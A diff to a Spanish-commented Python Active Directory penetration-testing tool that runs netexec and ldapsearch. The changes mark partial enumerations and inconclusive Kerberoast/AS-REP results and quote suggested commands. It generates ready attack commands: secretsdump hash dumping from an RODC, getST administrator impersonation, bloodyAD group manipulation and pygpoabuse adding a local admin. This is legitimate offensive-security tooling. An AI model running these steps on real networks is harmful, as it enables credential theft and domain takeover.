     Deduplicado por marcador (en un DC, SMB y LDAP enumeran lo mismo) — ver `_add_once` para
@@ -18532,7 +18627,11 @@ def _surface_ad_enum(res, u, mod, out, base=None, seen=None, is_dc=True, ip=None
     Visto en vivo en MS01/SQL01 (172.16.7.50/.60): salía "4 usuarios del dominio: Administrator,
     Guest, DefaultAccount, WDAGUtilityAccount" cuando son 4 cuentas locales. Por eso la etiqueta y
     el marcador cambian con is_dc — y el marcador distinto evita además que el salto DC-only de
-    _creds_enum (que busca "usuarios del dominio" en `seen`) se dispare por una lista local."""
+    _creds_enum (que busca "usuarios del dominio" en `seen`) se dispare por una lista local.
+
+    `rc` de _run_capture_progressive: None o negativo = enumeración cortada → se dice PARCIAL, con
+    otro texto y marcador (ni --resume ni el salto de SMB deben darla por completa)."""
+    cut = rc is None or rc < 0
     users = []
     if mod == "--users":
         users = _parse_nxc_userlist(out)
@@ -18540,18 +18639,26 @@ def _surface_ad_enum(res, u, mod, out, base=None, seen=None, is_dc=True, ip=None
         users = list(dict.fromkeys(
             x for x in re.findall(r"\d+:\s+[^\s\\]+\\(.+?)\s+\(SidTypeUser\)", out)
             if not x.endswith("$")))
-    if users:
+    # Se mezcla SIEMPRE, aunque el hallazgo se deduplique: una 2ª enumeración puede traer más
+    # nombres que una 1ª cortada.
+    if users and base:
+        try:
+            _merge_write_ad_users(base, users)
+        except OSError as _swallowed:
+            warn(f"no pude guardar la lista de usuarios AD (ad_users.txt): {_swallowed}")
+    tip = f" (→ {base / 'ad_users.txt'})" if base else ""
+    names = ", ".join(users[:20]) + (" …" if len(users) > 20 else "")
+    if cut and mod in ("--users", "--rid-brute"):
+        what = "usuarios de dominio" if is_dc else "cuentas locales"
+        _add_once(res, "alta" if users else "info",
+                  f"{'AD' if is_dc else 'SAM'} (cred {u}): lista PARCIAL de {what} — «{mod}» se cortó antes de "
+                  f"terminar (estancamiento o techo de tiempo); {len(users)} visto(s){tip if users else ''}"
+                  + (f": {names}" if users else "") + ". NO la des por completa: repite a mano",
+                  f"lista PARCIAL de {what}", seen)
+    elif users:
         where = "usuarios del dominio" if is_dc else "cuentas locales (SAM)"
         prefix = "AD" if is_dc else "SAM"
-        tip = f" (→ {base / 'ad_users.txt'})" if base else ""
-        if _add_once(res, "alta",
-                     f"{prefix} (cred {u}): {len(users)} {where}{tip}: "
-                     + ", ".join(users[:20]) + (" …" if len(users) > 20 else ""),
-                     where, seen) and base:
-            try:
-                _merge_write_ad_users(base, users)
-            except OSError as _swallowed:
-                warn(f"no pude guardar la lista de usuarios AD (ad_users.txt): {_swallowed}")
+        _add_once(res, "alta", f"{prefix} (cred {u}): {len(users)} {where}{tip}: {names}", where, seen)
     if mod == "--pass-pol":
         prefix = "AD" if is_dc else "SAM"
         pol = _parse_pass_pol(out)
@@ -18574,7 +18681,8 @@ def _surface_ad_enum(res, u, mod, out, base=None, seen=None, is_dc=True, ip=None
                       f"AD (cred {u}): {len(protected)} cuenta(s) de alto valor (adminCount=1, protegidas por "
                       "AdminSDHolder — miembros actuales o pasados de grupos privilegiados): "
                       + ", ".join(protected[:20]) + (" …" if len(protected) > 20 else "")
-                      + " — son los objetivos prioritarios (kerberoast/AS-REP/ACL dirigidos a ESTAS cuentas primero)",
+                      + " — son los objetivos prioritarios (kerberoast/AS-REP/ACL dirigidos a ESTAS cuentas primero)"
+                      + (" (lista PARCIAL: enumeración cortada)" if cut else ""),
                       "admincount-list", seen)
     # AD#3: usuarios con PASSWD_NOTREQD (userAccountControl & 32). Distinto del pre2k de EQUIPOS: aquí
     # una cuenta de USUARIO admite tener contraseña VACÍA → candidata a login sin contraseña (1 intento
@@ -18745,7 +18853,7 @@ def _creds_enum_smb(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, doma
         rc, out = _run_capture_progressive([nxc, "smb", ip] + A() + [mod],
                                            timeout=1800, stall_timeout=300, quiet=True)
         _step(res, f"{nxc} smb {ip} {shown_auth} {mod}", rc == 0, mask(out), note=note)
-        _surface_ad_enum(res, u, mod, out, base, seen, is_dc=is_dc, ip=ip)
+        _surface_ad_enum(res, u, mod, out, base, seen, is_dc=is_dc, ip=ip, rc=rc)
     # --loggedon-users: ¿quién tiene sesión abierta AHORA en el objetivo? Necesita admin
     # LOCAL en la máquina (consulta wkssvc) — si la credencial es de bajo privilegio
     # devuelve 'Error enumerating logged on users' y el paso solo lo registra. Cuando SÍ
@@ -18889,7 +18997,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                                            timeout=1800, stall_timeout=300, quiet=True)
         # nxc sale con 0 aunque el login falle → exige además un '[+]' real (auditoría E5).
         _step(res, f"{nxc} ldap {ip} {shown_auth} {mod}", rc == 0 and _nxc_login_ok(out), mask(out), note=note)
-        _surface_ad_enum(res, u, mod, out, base, seen, is_dc=is_dc, ip=ip)
+        _surface_ad_enum(res, u, mod, out, base, seen, is_dc=is_dc, ip=ip, rc=rc)
     # Membresía de los grupos que dan el dominio: '--groups "Domain Admins"' imprime SUS
     # MIEMBROS (el '--groups' de arriba, sin argumento, solo lista grupos con su recuento).
     # Saber QUIÉN es Domain/Enterprise Admin con una credencial ya validada enfoca el resto
@@ -18924,7 +19032,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                       f"miembros {grp}", seen)
             if not any(m.lower() == u.lower() for m in members):
                 continue
-            _sec_url = secret if SHOW_SECRETS else "***"
+            _sec_url = shlex.quote(secret) if SHOW_SECRETS else "***"
             if grp in ("Domain Admins", "Enterprise Admins"):
                 # BUG real corregido aquí (operador real: Administrator confirmado
                 # Domain Admin — Pwn3d! por LDAP/SMB/WINRM/WMI — pero el informe nunca
@@ -19125,7 +19233,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # Solo con SECRETO EN CLARO (ldapsearch no soporta pass-the-hash) — con -H (hash)
         # se salta. La contraseña va por -y FICHERO (0600, el mismo sec_file de nxc -p),
         # nunca en el argv/ps.
-        _ld_state = {"err": None}
+        _ld_state = {"err": None, "fail": []}
 
         def _ldq(cmd, **kw):
             """ldapsearch del bloque: si un bind falla (credencial rechazada, firma LDAP obligatoria…)
@@ -19141,6 +19249,10 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                     f"LDAP (cred {u}): las consultas ldapsearch (trusts, pre2k, delegación, RODC, RBCD, GPO, "
                     f"LAPS…) NO se pudieron comprobar: el bind falló — «{_err}». Se omiten el resto para no "
                     "encadenar binds fallidos; NO significa que no haya nada"))
+            else:
+                _qerr = _ldapsearch_query_error(_rc, _o)
+                if _qerr:   # las demás consultas siguen: el bind funciona
+                    _ld_state["fail"].append((cmd[cmd.index("-b") + 2], _qerr))
             return _rc, _o
 
         if domain and ldap_pw and have("ldapsearch"):
@@ -19267,7 +19379,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 # Enumerar la PRP (quién se puede / ya está cacheado) — siempre útil, solo lectura.
                 res["next"].append(
                     f"nxc ldap {ip} {shown_auth} --query "
-                    f"'(sAMAccountName={_roname})' "
+                    f"{shlex.quote(f'(sAMAccountName={_roname})')} "
                     "'msDS-RevealOnDemandGroup msDS-NeverRevealGroup msDS-RevealedUsers'"
                     f"   # PRP del RODC {_roname}: quién SÍ se puede cachear, quién NUNCA y quién YA "
                     "está cacheado (su hash NT sería extraíble volcando el RODC)")
@@ -19280,7 +19392,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                               + " — sus hashes NT son extraíbles volcando ESTE RODC (no el DC escribible)")
                     if _add_once(res, "critica", _rev_f, f"rodc-revealed {_roname}", seen):
                         _attach_cmd(res, _rev_f, [
-                            f"{_impacket_suggest_bin('secretsdump')} '{domain}/{u}:{_url_sec(secret)}'@{_rohost}"
+                            f"{_impacket_suggest_bin('secretsdump')} {domain}/{shlex.quote(u)}:{_url_sec(secret)}@{_rohost}"
                             "   # con admin/replicación EN el RODC, vuelca lo que tiene cacheado (las "
                             "cuentas de msDS-RevealedUsers) — pon el FQDN real del RODC; NO da el krbtgt del dominio"])
                         # R1: las cuentas cacheadas son reales y de alto valor → al pool de
@@ -19307,7 +19419,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                         "si controlas esa cuenta (reset de contraseña, ACL abusable…) puedes manipular su PRP")
                 # Cadena de manipulación de la PRP (Garfield) — SIEMPRE manual, no se ejecuta nada.
                 res["next"].append(
-                    f"bloodyAD -u {shlex.quote(u)} -p '{_sec_disp(secret)}' -d {domain} --host {ip} "
+                    f"bloodyAD -u {shlex.quote(u)} -p {_sec_disp(secret)} -d {domain} --host {ip} "
                     "add groupMember 'Allowed RODC Password Replication Group' 'OBJETIVO_PRIVILEGIADO'"
                     "   # PASO MANUAL (cadena Garfield): SOLO con escritura sobre el grupo/atributo — mete "
                     "un objetivo privilegiado en la lista cacheable, fuerza que el RODC cachee su secreto "
@@ -19394,7 +19506,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 if _add_once(res, "critica" if _pt else "alta", _cd_f, f"constrained-deleg {_cdname}", seen):
                     res["next"].append(
                         f"{_impacket_suggest_bin('getST')} -spn '{_tgt}' -impersonate administrator "
-                        f"-dc-ip {ip} '{domain}/{_cdname}:CONTRASEÑA_O_HASH_DE_{_cdname}'"
+                        f"-dc-ip {ip} {shlex.quote(f'{domain}/{_cdname}:CONTRASEÑA_O_HASH_DE_{_cdname}')}"
                         "   # PASO MANUAL: necesitas el secreto/hash de ESA cuenta (no el tuyo); pide un "
                         "ticket a nombre de 'administrator' contra el SPN delegado → psexec -k con el .ccache")
             # RBCD YA configurado (msDS-AllowedToActOnBehalfOfOtherIdentity poblado): alguien
@@ -19418,8 +19530,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                          "backdoor de persistencia). Resuelve QUIÉN tiene el permiso")
                 if _add_once(res, "alta", _rb_f, "rbcd-existing", seen):
                     res["next"].append(
-                        f"bloodyAD -u {shlex.quote(u)} -p '{_sec_disp(secret)}' -d {domain} --host {ip} "
-                        f"get object '{rbcd_set[0]}' --attr msDS-AllowedToActOnBehalfOfOtherIdentity"
+                        f"bloodyAD -u {shlex.quote(u)} -p {_sec_disp(secret)} -d {domain} --host {ip} "
+                        f"get object {shlex.quote(rbcd_set[0])} --attr msDS-AllowedToActOnBehalfOfOtherIdentity"
                         "   # resuelve el SID que tiene RBCD sobre ese equipo (el atributo es un SD binario); "
                         "si controlas esa cuenta, getST -impersonate administrator contra el equipo")
             # Shadow Credentials YA puestas (msDS-KeyCredentialLink poblado en una cuenta de
@@ -19446,7 +19558,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                     res["next"].append(
                         f"certipy shadow list -u {shlex.quote(u + '@' + domain)} "
                         f"{('-hashes ' + _sec_disp(secret, True)) if is_hash else ('-p ' + _sec_disp(secret))} "
-                        f"-dc-ip {ip} -account '{shadow_set[0]}'"
+                        f"-dc-ip {ip} -account {shlex.quote(shadow_set[0])}"
                         "   # lista las claves del KeyCredentialLink de esa cuenta; con escritura sobre "
                         "ella, 'certipy shadow auto' añade la tuya y saca su hash NT vía PKINIT")
             # AD#7: cuentas de EQUIPO con pwdLastSet MUY antiguo (> 1 año). Una cuenta de
@@ -19512,7 +19624,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                         "Owner/ACEs con WriteDacl/GenericWrite/WriteOwner/GenericAll de un trustee que controles "
                         "(repite por GPO; o BloodHound: nodo GPO → 'Inbound Object Control') — solo lectura")
                     res["next"].append(
-                        f"pygpoabuse {domain}/{shlex.quote(u)}:'{_sec_disp(secret)}' -gpo-id {_nondef_gpos[0]['guid']} "
+                        f"pygpoabuse {domain}/{shlex.quote(u)}:{_sec_disp(secret)} -gpo-id {_nondef_gpos[0]['guid']} "
                         "-command 'net localgroup administrators TU_USUARIO /add' -dc-ip " + ip
                         + "   # SOLO si confirmas que puedes ESCRIBIR ese GPO (paso arriba): inyecta una tarea → "
                         "admin local donde aplica el GPO; espera al gpupdate (~90 min). En Windows: SharpGPOAbuse. "
@@ -19544,6 +19656,13 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                         f"nxc ldap {ip} {shown_auth} -M laps   # reintenta la lectura de LAPS con ESTA credencial; "
                         f"si no devuelve nada, en BloodHound marca {laps_comps[0]} y mira 'Inbound Object Control' "
                         "→ quién tiene ReadLAPSPassword/AllExtendedRights (ese principal lee la contraseña) — solo lectura")
+        if _ld_state["fail"]:
+            _flt, _qerr = _ld_state["fail"][0]
+            _add_once(res, "info",
+                      f"LDAP (cred {u}): {len(_ld_state['fail'])} consulta(s) ldapsearch NO se pudieron comprobar "
+                      f"por completo — p. ej. {_flt} → «{_qerr}». Lo que no aparezca de ellas NO significa que no "
+                      "exista (mira la salida de esos pasos y repítelas a mano)",
+                      f"LDAP (cred {u}): ldapsearch incompleto", seen)
         if not (domain and ldap_pw and have("ldapsearch")):
             # Antes el bloque entero se omitía sin dejar rastro (auditoría LDAP E2): ni paso, ni
             # aviso, ni 'missing'. Con hash/contraseña vacía/sin dominio/sin ldapsearch no hay
@@ -19818,6 +19937,11 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 "con el DC (KRB_AP_ERR_SKEW/clock skew). NO significa que no haya cuentas con SPN: "
                 "sincroniza el reloj y repite, no lo des por limpio."))
             res["next"].append(f"sudo ntpdate {ip} && {k_shown}   # repite tras sincronizar el reloj (clock skew detectado)")
+        elif _getuserspns_have and "No entries found" not in (out or ""):
+            _why = "timeout" if rc is None else (_tool_error_line(out) or "ni hashes ni «No entries found» en la salida")
+            res["findings"].append(("media",
+                f"LDAP (cred {u}): Kerberoast (GetUserSPNs) NO CONCLUYENTE — «{mask(_why)}». NO significa que no "
+                "haya cuentas con SPN: repite a mano el comando del paso"))
     else:
         res["next"].append(
             f"{getuserspns} DOMINIO/{shlex.quote(u)}:'<pass>' -request -dc-ip {ip} -outputfile {kerb_outfile}   "
@@ -19871,6 +19995,11 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 "con el DC (KRB_AP_ERR_SKEW/clock skew). NO significa que no haya cuentas sin preauth: "
                 "sincroniza el reloj y repite, no lo des por limpio."))
             res["next"].append(f"sudo ntpdate {ip} && {g_shown}   # repite tras sincronizar el reloj (clock skew detectado)")
+        elif _getnpusers_have and "No entries found" not in (out or ""):
+            _why = "timeout" if rc is None else (_tool_error_line(out) or "ni hashes ni «No entries found» en la salida")
+            res["findings"].append(("media",
+                f"LDAP (cred {u}): AS-REP roast (GetNPUsers) NO CONCLUYENTE — «{mask(_why)}». NO significa que no "
+                "haya cuentas sin preauth: repite a mano el comando del paso"))
     else:
         res["next"].append(
             f"{getnpusers} DOMINIO/{shlex.quote(u)}:'<pass>' -request -dc-ip {ip} -outputfile {asrep_outfile}   "
